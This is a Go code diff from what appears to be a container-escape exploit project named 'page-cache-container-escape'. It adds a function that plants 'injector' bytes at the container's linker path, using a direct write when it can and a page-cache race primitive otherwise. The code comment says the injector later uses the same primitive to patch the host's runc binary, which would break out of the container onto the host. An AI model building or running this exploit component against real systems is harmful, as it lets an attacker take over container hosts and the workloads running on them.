@@ -5,6 +5,7 @@ import (
 	"errors"
 	"fmt"
 	"io/fs"
+	"os"
 	"strings"
 
 	"page-cache-container-escape/internal/core"
@@ -49,4 +50,39 @@ func ClassifyWriteError(err error, targetDesc string) (cause, hint string) {
 	default:
 		return fmt.Sprintf("failed to write %s page cache", targetDesc), "see diagnostics for the underlying error"
 	}
+}
+
+// WriteInjectorFile writes injector bytes to the container linker path. When
+// the path is a runtime-created/persistent placeholder writable by this
+// process, a normal direct write is much faster than page-cache race writes
+// and works without the vulnerability (the injector itself still uses the
+// primitive later to patch host runc). Existing read-only image linkers fall
+// back to the selected primitive so the write stays memory-only.
+func WriteInjectorFile(ctx context.Context, p core.Primitive, path string, data []byte, preferDirect bool) (string, error) {
+	if preferDirect {
+		if err := writeFileDirect(path, data, 0755); err == nil {
+			return "direct", nil
+		}
+	}
+	if err := WritePageCache(ctx, p, path, 0, data); err != nil {
+		return "", err
+	}
+	return "page-cache", nil
+}
+
+func writeFileDirect(path string, data []byte, perm os.FileMode) error {
+	f, err := os.OpenFile(path, os.O_WRONLY|os.O_TRUNC|os.O_CREATE, perm)
+	if err != nil {
+		return err
+	}
+	if _, err := f.Write(data); err != nil {
+		f.Close()
+		return err
+	}
+	_ = f.Chmod(perm)
+	_ = f.Sync()
+	if err := f.Close(); err != nil {
+		return err
+	}
+	return nil
 }
